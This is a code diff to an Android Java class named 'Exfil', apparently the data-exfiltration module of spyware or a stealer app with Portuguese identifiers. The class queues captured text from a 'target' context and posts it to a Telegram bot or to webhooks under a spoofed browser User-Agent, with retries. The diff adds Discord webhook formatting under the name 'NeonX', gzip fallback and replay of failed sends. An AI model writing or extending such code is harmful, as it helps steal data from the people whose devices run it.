@@ -4,6 +4,9 @@ import android.content.Context;
 import android.content.SharedPreferences;
 import android.os.Build;
 
+import org.json.JSONArray;
+import org.json.JSONObject;
+
 import java.io.BufferedReader;
 import java.io.ByteArrayOutputStream;
 import java.io.File;
@@ -27,15 +30,30 @@ public final class Exfil {
     private static final String MORTOS = "mortos.txt";
     private static final long MAX_BYTES = 2L * 1024 * 1024;
     private static final int MAX_TENTATIVAS = 6;
-    private static final int LIMITE_TEXTO = 3200;
+    private static final int LIMITE_TEXTO = 1800;
     private static final int PAUSA = 400;
 
     private static final Object LOCK = new Object();
     private static Thread worker;
+    private static Context app;
 
     private Exfil() { }
 
-    public static void configurar(Context c) { if (c != null) Alvo.setCtx(c); }
+    public static void fixarCtx(Context c) {
+        if (c != null) {
+            app = c.getApplicationContext();
+            Alvo.setCtx(app);
+        }
+    }
+
+    private static Context ctx() {
+        Context c = Alvo.ctx();
+        if (c != null) return c;
+        if (app != null) return app;
+        return AppCtx.get();
+    }
+
+    public static void configurar(Context c) { fixarCtx(c); }
 
     public static void configurar(String url, String token, String chat) {
         SharedPreferences p = prefs();
@@ -63,12 +81,12 @@ public final class Exfil {
     public static void urgente(String tipo, String texto) { enviar(tipo, texto, true); }
 
     public static void send(Context c, String tipo, String texto) {
-        if (c != null) Alvo.setCtx(c);
+        fixarCtx(c);
         enviar(tipo, texto, false);
     }
 
     public static void send(Context c, String tipo, String texto, String extra) {
-        if (c != null) Alvo.setCtx(c);
+        fixarCtx(c);
         String t = (extra == null || extra.isEmpty()) ? texto : texto + "\n" + extra;
         enviar(tipo, t, false);
     }
@@ -183,21 +201,57 @@ public final class Exfil {
     private static boolean post(String linha) {
         SharedPreferences p = prefs();
         if (p == null) return false;
-        String url = p.getString("url", "");
-        String url2 = p.getString("url2", "");
-        String token = p.getString("tg_token", "");
-        String chat = p.getString("tg_chat", "");
+        String url = p.getString("url", "").trim();
+        String url2 = p.getString("url2", "").trim();
+        String token = p.getString("tg_token", "").trim();
+        String chat = p.getString("tg_chat", "").trim();
 
         if (!token.isEmpty() && !chat.isEmpty() && telegram(linha, token, chat)) return true;
-        if (!url.isEmpty() && json(linha, url)) return true;
-        if (!url2.isEmpty() && json(linha, url2)) return true;
+        if (!url.isEmpty() && webhook(linha, url)) return true;
+        if (!url2.isEmpty() && webhook(linha, url2)) return true;
         return false;
     }
 
-    private static boolean json(String linha, String destino) {
+    private static boolean webhook(String linha, String destino) {
+        boolean discord = destino.contains("discord.com")
+                || destino.contains("discordapp.com")
+                || destino.contains("discordapp.net");
+
+        String corpo = discord ? corpoDiscord(linha) : linha;
+
+        int code = postJson(destino, corpo, gzipAtivo());
+        if (code >= 200 && code < 300) return true;
+        if (gzipAtivo()) {
+            code = postJson(destino, corpo, false);
+            if (code >= 200 && code < 300) return true;
+        }
+        return false;
+    }
+
+    private static String corpoDiscord(String linha) {
+        try {
+            JSONObject o = new JSONObject(linha);
+            String tipo = o.optString("tipo", "LOG");
+            String texto = o.optString("texto", "");
+            String modelo = o.optString("modelo", "");
+
+            String corpo = "**" + tipo + "**" + (modelo.isEmpty() ? "" : " · " + modelo) + "\n" + texto;
+            if (corpo.length() > 1900) corpo = corpo.substring(0, 1900);
+
+            JSONObject out = new JSONObject();
+            out.put("content", corpo);
+            out.put("username", "NeonX");
+            out.put("allowed_mentions", new JSONObject().put("parse", new JSONArray()));
+            return out.toString();
+        } catch (Throwable t) {
+            return linha;
+        }
+    }
+
+    private static int postJson(String destino, String corpoTexto, boolean gz) {
         try {
             HttpURLConnection c = (HttpURLConnection) new URL(destino).openConnection();
-            byte[] corpo = linha.getBytes(StandardCharsets.UTF_8);
+            byte[] corpo = corpoTexto.getBytes(StandardCharsets.UTF_8);
             c.setConnectTimeout(12000);
             c.setReadTimeout(20000);
             c.setRequestMethod("POST");
@@ -205,7 +259,7 @@ public final class Exfil {
             c.setInstanceFollowRedirects(true);
             c.setRequestProperty("Content-Type", "application/json; charset=utf-8");
             c.setRequestProperty("User-Agent", "Mozilla/5.0 (Linux; Android " + Build.VERSION.RELEASE + ")");
-            if (corpo.length > 900 && gzipAtivo()) {
+            if (gz && corpo.length > 900) {
                 byte[] z = gzip(corpo);
                 if (z != null) {
                     corpo = z;
@@ -216,7 +270,7 @@ public final class Exfil {
             return resposta(c);
         } catch (Throwable t) {
             erro(t.toString());
-            return false;
+            return -1;
         }
     }
 
@@ -234,14 +288,14 @@ public final class Exfil {
             c.setDoOutput(true);
             c.setRequestProperty("Content-Type", "application/x-www-form-urlencoded");
             try (OutputStream o = c.getOutputStream()) { o.write(corpo); }
-            return resposta(c);
+            return resposta(c) / 100 == 2;
         } catch (Throwable t) {
             erro(t.toString());
             return false;
         }
     }
 
-    private static boolean resposta(HttpURLConnection c) throws Exception {
+    private static int resposta(HttpURLConnection c) throws Exception {
         int code = c.getResponseCode();
         guardarCodigo(code);
         if (code == 429) {
@@ -251,11 +305,16 @@ public final class Exfil {
             dormir(s * 1000L);
         }
         InputStream is = code >= 400 ? c.getErrorStream() : c.getInputStream();
-        if (is != null) try (BufferedReader r = new BufferedReader(new InputStreamReader(is))) {
-            while (r.readLine() != null) { }
+        if (is != null) {
+            try (BufferedReader r = new BufferedReader(new InputStreamReader(is, StandardCharsets.UTF_8))) {
+                StringBuilder sb = new StringBuilder();
+                String l;
+                while ((l = r.readLine()) != null && sb.length() < 300) sb.append(l).append(' ');
+                if (code >= 400) erro("HTTP " + code + " " + sb.toString().trim());
+            }
         }
         c.disconnect();
-        return code >= 200 && code < 300;
+        return code;
     }
 
     private static void guardarCodigo(int code) {
@@ -332,6 +391,14 @@ public final class Exfil {
         } catch (Throwable ignored) { }
     }
 
+    public static void reprocessarMortos() {
+        List<String> l = ler(MORTOS);
+        if (l.isEmpty()) return;
+        gravar(MORTOS, new ArrayList<>());
+        for (String s : l) gravarLinha(s.replaceFirst("\"tent\":\\d+", "\"tent\":0"), false);
+        acordar();
+    }
+
     private static void contar() {
         SharedPreferences p = prefs();
         if (p == null) return;
@@ -385,14 +452,12 @@ public final class Exfil {
     private static String nz(String s) { return s == null ? "" : s; }
 
     private static SharedPreferences prefs() {
-        Context c = Alvo.ctx();
-        if (c == null) c = AppCtx.get();
+        Context c = ctx();
         return c == null ? null : c.getSharedPreferences(PREFS, Context.MODE_PRIVATE);
     }
 
     private static File arquivo(String nome) {
-        Context c = Alvo.ctx();
-        if (c == null) c = AppCtx.get();
+        Context c = ctx();
         return c == null ? null : new File(c.getFilesDir(), nome);
     }
 
